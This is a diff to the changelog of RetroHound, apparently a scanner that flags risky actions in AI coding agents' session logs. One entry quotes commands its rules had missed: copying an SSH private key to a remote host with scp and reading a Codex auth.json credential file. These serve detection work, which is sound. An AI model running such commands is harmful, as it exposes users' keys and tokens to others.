@@ -21,6 +21,7 @@ and versions follow [Semantic Versioning](https://semver.org/).
 ### Added
 - Contributors can run `bun run evals`: 600 synthetic sessions through all three collectors, with misses and false alarms per
   agent, lane and rule, and ten harmless phrasings scored apart.
+- Codex: an image the agent opened (`view_image`) is indexed as a file read with its path, so the file rules see it.
 - Two computed fields for rules, `command_line_code` and `local_variable_request` (`docs/logsource.md`).
 - Contributors can run `bun run rule-map` to list reporting rules, fixture folders, lanes and OWASP ASI tags as JSON.
 - `hook install --agent codex` and `--agent antigravity` work on Windows when Node or RetroHound is in a path with spaces,
@@ -48,7 +49,7 @@ and versions follow [Semantic Versioning](https://semver.org/).
 - `control_plane_agent_config_risky_shell_write` no longer fires on a Python one-liner that only prints a JSON settings file.
 - The project of a Claude Code or Codex session is the folder it started in, not the one the agent last changed into, so
   `files_write_outside_project` sees a write after `cd /etc` and stays quiet after `cd` into a subfolder. The next scan
-  re-reads all sessions once (`claude-code/v5`, `codex/v10`, `antigravity/v6`).
+  re-reads all sessions once (`claude-code/v5`, `codex/v11`, `antigravity/v6`).
 - Windows: rules missed PowerShell and cmd commands that name a file with backslashes (`scp $HOME\.ssh\id_rsa host:`,
   `Get-Content $HOME\.codex\auth.json`), because `command_line_unquoted` dropped them as Bash escapes.
 - Codex: a web search that ran several queries was indexed with only the first; all are kept now (`codex/v9`, so the next
